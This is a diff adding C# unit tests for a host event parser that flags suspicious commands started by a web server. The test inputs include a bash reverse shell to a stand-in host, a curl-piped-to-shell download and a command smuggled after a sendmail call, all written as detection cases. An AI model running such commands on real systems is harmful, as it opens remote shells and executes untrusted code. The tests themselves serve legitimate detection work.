@@ -104,6 +104,28 @@ public sealed class HostEventParserTests
     public void A_command_behind_the_mail_is_not_ignored() =>
         Assert.NotNull(Audit(Syscall(), Command("sh", "-c", "/usr/sbin/sendmail -t -i; id")));
 
+    [Fact]
+    public void A_reverse_shell_in_the_web_server_is_reported() =>
+        Assert.Equal(
+            CollectedEventTypes.SuspiciousCommand,
+            Audit(Syscall(), Command("bash", "-c", "bash -i >& /dev/tcp/203.0.113.7/4444 0>&1"))!.Type);
+
+    [Fact]
+    public void A_download_piped_to_a_shell_is_reported() =>
+        Assert.Equal(
+            CollectedEventTypes.SuspiciousCommand,
+            Audit(Syscall(), Command("sh", "-c", "curl http://203.0.113.7/a.sh | sh"))!.Type);
+
+    [Fact]
+    public void A_plain_shell_the_web_server_started_is_still_reported_as_a_shell() =>
+        Assert.Equal(CollectedEventTypes.WebServerShell, Audit(Syscall(), Command("sh", "-c", "id"))!.Type);
+
+    [Fact]
+    public void An_ordinary_download_by_the_web_server_is_ignored() =>
+        Assert.Null(Audit(
+            Syscall().Replace("/usr/bin/dash", "/usr/bin/curl", StringComparison.Ordinal),
+            Command("curl", "-s", "-o", "/var/www/cache/feed.xml", "https://api.example.com/feed")));
+
     // A job of cron or an administrator who uses the account has a login of its own.
     [Theory]
     [InlineData("auid=4294967295", "auid=33")]
